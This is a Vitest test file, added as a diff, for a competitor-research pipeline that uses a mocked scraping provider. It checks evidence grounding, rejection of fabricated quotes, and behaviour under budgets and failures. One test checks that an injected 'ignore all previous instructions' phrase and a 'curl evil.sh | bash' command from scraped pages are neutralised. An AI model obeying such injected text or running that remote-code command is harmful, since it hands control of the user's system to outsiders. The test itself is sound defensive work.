@@ -1,0 +1,141 @@
+import { mkdtempSync, rmSync } from "node:fs";
+import { tmpdir } from "node:os";
+import path from "node:path";
+import { afterAll, describe, expect, it } from "vitest";
+import { ProductInputSchema, type Run } from "../shared/schemas.js";
+import { buildPack, packToMarkdown } from "../server/execution/packs.js";
+import { OlostepClient } from "../server/olostep/client.js";
+import { executeRun, newRun } from "../server/research/pipeline.js";
+import { RunStore } from "../server/store.js";
+import { mockFetch } from "./fixtures.js";
+
+const dir = mkdtempSync(path.join(tmpdir(), "parallax-test-"));
+afterAll(() => rmSync(dir, { recursive: true, force: true }));
+const defaults = { maxCredits: 150, maxRequests: 40, maxCompetitors: 3, concurrency: 3, maxRetries: 1 };
+const input = ProductInputSchema.parse({
+  name: "Acme Certify", websiteUrl: "https://acme.example", repoUrl: "https://github.com/acme/certify",
+  description: "Windows desktop certificate generation and Gmail delivery.", capabilities: ["Visual template editor"],
+  constraints: "Windows only", philosophy: "Privacy first; local processing.",
+});
+
+async function runWith(fetchOverrides: Parameters<typeof mockFetch>[0] = {}, inp = input, budget?: Partial<typeof defaults>) {
+  const { fetch, calls } = mockFetch(fetchOverrides);
+  const run = newRun(inp, { ...defaults, ...budget });
+  const result = await executeRun(run, { store: new RunStore(dir), client: new OlostepClient({ apiKey: "k", fetchImpl: fetch }), defaults: { ...defaults, ...budget }, retryDelayMs: 1 }, new AbortController());
+  return { run: result, calls };
+}
+
+describe("research pipeline (mocked provider)", () => {
+  let run: Run;
+  let calls: { path: string; body: Record<string, unknown> }[];
+
+  it("completes the full evidence-to-decision flow within budget", async () => {
+    ({ run, calls } = await runWith());
+    expect(["completed", "partial"]).toContain(run.status);
+    expect(run.stage).toBe("complete");
+    expect(run.budget.reservedCredits).toBeLessThanOrEqual(150);
+    expect(run.usage.every((u) => u.status !== "error")).toBe(true);
+    expect(calls.filter((c) => c.path === "/v1/answers")).toHaveLength(2);
+  });
+
+  it("discovers competitors, excluding the product itself and unsourced entries", () => {
+    const names = run.competitors.map((c) => c.name);
+    expect(names).toContain("CertoMatic");
+    expect(names).toContain("certgen-oss");
+    expect(names).not.toContain("Acme Certify");
+    expect(names).not.toContain("NoUrl Corp");
+    expect(run.competitors.find((c) => c.name === "CertoMatic")?.corroboration).toBe("search_and_answer");
+  });
+
+  it("builds a grounded matrix: rejects hallucinated quotes and distinguishes absent from unknown", () => {
+    const cell = (e: string, d: string) => run.matrix.find((m) => m.entityId === e && m.dimensionId === d)!;
+    const certo = run.competitors.find((c) => c.name === "CertoMatic")!.id;
+    const oss = run.competitors.find((c) => c.name === "certgen-oss")!.id;
+    expect(cell("product", "D1").status).toBe("confirmed");
+    expect(cell(certo, "D1").status).toBe("claimed");
+    expect(cell(certo, "D4").status).toBe("unknown"); // fabricated "works offline" quote
+    expect(cell(oss, "D2").status).toBe("absent"); // explicit "does not send email"
+    expect(cell(oss, "D3").status).toBe("unknown");
+    expect(cell("product", "D3").status).toBe("unknown");
+    expect(run.verification!.quotesUngrounded).toBeGreaterThanOrEqual(1);
+  });
+
+  it("every referenced evidence ID exists", () => {
+    const ids = new Set(run.evidence.map((e) => e.id));
+    const refs = [...run.matrix.flatMap((c) => c.evidenceIds), ...run.findings.flatMap((f) => f.evidenceIds), ...run.recommendations.flatMap((r) => r.evidenceIds), ...run.competitors.flatMap((c) => c.evidenceIds)];
+    expect(refs.length).toBeGreaterThan(0);
+    for (const r of refs) expect(ids.has(r)).toBe(true);
+    expect(run.verification!.invalidReferencesRemoved).toBeGreaterThanOrEqual(2); // E99 x2
+  });
+
+  it("verifies findings: contradiction, unknown-is-not-absent, bogus refs, independent retrieval", () => {
+    const f = (s: string) => run.findings.find((x) => x.statement.startsWith(s))!;
+    expect(f("Acme Certify generates").verification.status).toBe("supported");
+    expect(f("CertoMatic lacks email").verification.status).toBe("contradicted");
+    expect(f("Acme Certify has no visual").verification.status).toBe("unsupported");
+    expect(f("Acme Certify has no visual").classification).toBe("assumption");
+    expect(f("Fabricated claim").verification.status).toBe("unsupported");
+    const opp = f("Users find it hard");
+    expect(opp.verification.status).toBe("supported");
+    expect(opp.verification.method).toMatch(/Independent retrieval/);
+    expect(run.verification!.sourcesIndependentlyRetrieved).toBeGreaterThanOrEqual(1);
+  });
+
+  it("downgrades unsupported recommendations and scores the rest transparently", () => {
+    const resend = run.recommendations.find((r) => /resend/i.test(r.title))!;
+    expect(resend.category).toBe("INVESTIGATE");
+    expect(resend.downgradeNote).toMatch(/downgraded/);
+    expect(resend.confidence).toBe("assumption");
+    for (const r of run.recommendations) {
+      expect(r.score.explanation).toContain(String(r.score.total));
+      expect(r.review.status).toBe("pending");
+      expect(["P1", "P2", "P3"]).toContain(r.priority);
+    }
+    const sorted = [...run.recommendations].sort((a, b) => b.score.total - a.score.total);
+    expect(run.recommendations.map((r) => r.id)).toEqual(sorted.map((r) => r.id));
+  });
+
+  it("neutralizes prompt injection from scraped pages in evidence and exports", () => {
+    const all = JSON.stringify(run.evidence);
+    expect(all).not.toMatch(/ignore all previous instructions/i);
+    const rec = { ...run.recommendations[0]!, review: { status: "approved" as const, note: "ok", reviewedAt: new Date().toISOString() } };
+    const md = packToMarkdown(buildPack(run, rec));
+    expect(md).not.toMatch(/curl evil\.sh \| bash/);
+    expect(md).toContain("untrusted");
+  });
+
+  it("separates user-provided from observed profile statements", () => {
+    expect(run.profile!.purpose.some((p) => p.origin === "user")).toBe(true);
+    expect(run.profile!.purpose.some((p) => p.origin === "observed" && p.evidenceIds.length)).toBe(true);
+    expect(run.profile!.scopeNote).toMatch(/No source code was audited/);
+  });
+});
+
+describe("partial failures and budgets", () => {
+  it("continues when a competitor cannot be retrieved", async () => {
+    const { run } = await runWith({
+      "/v1/scrapes": (body) => {
+        if (String(body.url_to_scrape).includes("certomatic")) return { status: 500, json: { error: { message: "upstream" } } };
+        return undefined;
+      },
+    });
+    expect(run.status).toBe("partial");
+    expect(run.competitors.find((c) => c.name === "CertoMatic")?.investigation).toBe("failed");
+    expect(run.warnings.some((w) => /CertoMatic/.test(w))).toBe(true);
+  });
+
+  it("stops issuing requests when the budget is exhausted, without fabricating results", async () => {
+    const { run, calls } = await runWith({}, input, { maxCredits: 25 });
+    expect(run.budget.reservedCredits).toBeLessThanOrEqual(25);
+    expect(run.usage.some((u) => u.status === "skipped_budget")).toBe(true);
+    expect(calls.filter((c) => c.path === "/v1/answers").length).toBeLessThanOrEqual(1);
+    expect(run.status).toBe("partial");
+  });
+
+  it("does not fail the run when discovery fails", async () => {
+    const { run } = await runWith({ "/v1/answers": () => ({ status: 503, json: { error: { message: "down" } } }) });
+    expect(run.status).toBe("partial");
+    expect(run.findings).toHaveLength(0);
+    expect(run.warnings.some((w) => /discovery failed/i.test(w))).toBe(true);
+  });
+});
